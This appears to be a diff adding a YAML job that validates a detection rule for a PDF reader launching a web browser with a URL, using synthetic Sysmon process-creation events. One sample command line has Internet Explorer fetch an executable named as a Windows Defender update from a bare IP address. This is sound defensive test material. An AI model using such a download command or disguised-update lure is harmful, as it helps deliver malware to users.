@@ -1,0 +1,71 @@
+type: job
+name: Windows Phishing PDF File Executes URL Link
+detection:
+  source: escu
+  name: "ESCU - Windows Phishing PDF File Executes URL Link - Rule"
+  id: 2fa9dec8-9d8e-46d3-96c1-202c06f0e6e1
+description: |
+  Validates detection of a PDF reader starting a web browser. Sysmon EID 1
+  (Process Create) records a browser, for example firefox.exe or
+  iexplore.exe, started by a PDF reader, for example AcroRd32.exe or
+  FoxitPDFReader.exe, with a command line that carries a web address, for
+  example an http URL.
+mitre:
+  tactics: [initial-access]
+  techniques: [T1566.001]
+
+state:
+  domain_short:       CORP
+  domain_tld:         local
+  domain_short_lower: fn.lower(ref.domain_short)
+  domain_fqdn:        "${ref.domain_short_lower}.${ref.domain_tld}"
+  computer:           gen.hostname(class=windows-workstation, domain=ref.domain_fqdn)
+  username:           gen.username()
+  sysmon_pid:         gen.int(min=200, max=999)
+  sysmon_tid:         gen.int(min=1000, max=1999)
+  acrobat_record_id:  gen.int(min=10000, max=49999)
+  foxit_record_id:    gen.int(min=50000, max=99999)
+
+workloads:
+  - scenario: scenarios/windows/sysmon/process-create/pdf-reader-starts-browser-with-url
+    bindings:
+      domain_short:    ref.domain_short
+      domain_tld:      ref.domain_tld
+      computer:        ref.computer
+      username:        ref.username
+      sysmon_pid:      ref.sysmon_pid
+      sysmon_tid:      ref.sysmon_tid
+      event_record_id: ref.acrobat_record_id
+    expectation:
+      expected: alert
+      summary: "AcroRd32.exe starts firefox.exe with an http URL"
+      mitre:
+        tactics: [initial-access]
+        techniques: [T1566.001]
+
+  - scenario: scenarios/windows/sysmon/process-create/pdf-reader-starts-browser-with-url
+    bindings:
+      domain_short:        ref.domain_short
+      domain_tld:          ref.domain_tld
+      computer:            ref.computer
+      username:            ref.username
+      sysmon_pid:          ref.sysmon_pid
+      sysmon_tid:          ref.sysmon_tid
+      event_record_id:     ref.foxit_record_id
+      image:               'C:\Program Files\Internet Explorer\iexplore.exe'
+      file_version:        "11.00.14393.2007 (rs1_release.171231-1800)"
+      file_description:    Internet Explorer
+      product:             Internet Explorer
+      company:             Microsoft Corporation
+      original_file_name:  IEXPLORE.EXE
+      command_line:        '"C:\Program Files\Internet Explorer\iexplore.exe"  http://45.139.105.143/d/rsWinDefendUpdateCheck.exe'
+      current_directory:   'C:\Program Files (x86)\Foxit Software\Foxit PDF Reader\'
+      hashes:              "MD5=DED3D744D46A5CE7965CE2B75B54958A,SHA256=70C9616C026266BB3A1213BCC50E3A9A24238703FB7745746628D11163905D2F,IMPHASH=9BB01C801600CEBDCA166D0534E98CE6"
+      parent_image:        'C:\Program Files (x86)\Foxit Software\Foxit PDF Reader\FoxitPDFReader.exe'
+      parent_command_line: '"C:\Program Files (x86)\Foxit Software\Foxit PDF Reader\FoxitPDFReader.exe"'
+    expectation:
+      expected: alert
+      summary: "FoxitPDFReader.exe starts iexplore.exe with an http URL"
+      mitre:
+        tactics: [initial-access]
+        techniques: [T1566.001]
